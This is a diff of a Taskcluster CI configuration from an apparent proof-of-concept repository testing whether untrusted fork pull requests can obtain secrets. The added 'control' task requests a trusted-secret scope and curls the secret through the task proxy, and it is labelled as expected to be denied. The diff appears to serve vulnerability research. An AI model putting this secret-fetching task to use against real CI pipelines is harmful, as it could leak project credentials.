@@ -1,10 +1,25 @@
 version: 1
 policy:
   pullRequests: public_restricted
-tasks: []
-# Goes on the DEFAULT branch (main) of sys0xFF/tc-poc.
-# getRepoPolicy reads policy.pullRequests from the RAW default-branch YAML
-# (no json-e rendering), so this is all that's needed to make the repo
-# public_restricted. `tasks: []` keeps the default branch clean: a push of
-# this file does not try to create any task (no extra InsufficientScopes
-# commit comment).
+tasks:
+  - $if: 'tasks_for == "github-pull-request-untrusted"'
+    then:
+      taskId: {$eval: 'as_slugid("control")'}
+      created: {$fromNow: ''}
+      deadline: {$fromNow: '1 hour'}
+      provisionerId: docker-compose
+      workerType: generic-worker
+      # Same secret request as the v0 attacker â€” but a v1 head config.
+      scopes:
+        - "secrets:get:project/poc/trusted"
+      payload:
+        maxRunTime: 300
+        features:
+          taskclusterProxy: true
+        command:
+          - [sh, -c, 'curl -sS "$TASKCLUSTER_PROXY_URL/secrets/v1/secret/project/poc/trusted"']
+      metadata:
+        name: "v1 control task"
+        description: "Same untrusted fork PR, v1 head -> VersionOne honors tasks_for -> :pull-request-untrusted -> createTask DENIED (no secrets:get)"
+        owner: "axonogenesis@proton.me"
+        source: "https://github.com/sys0xFF/tc-poc-selfhost"
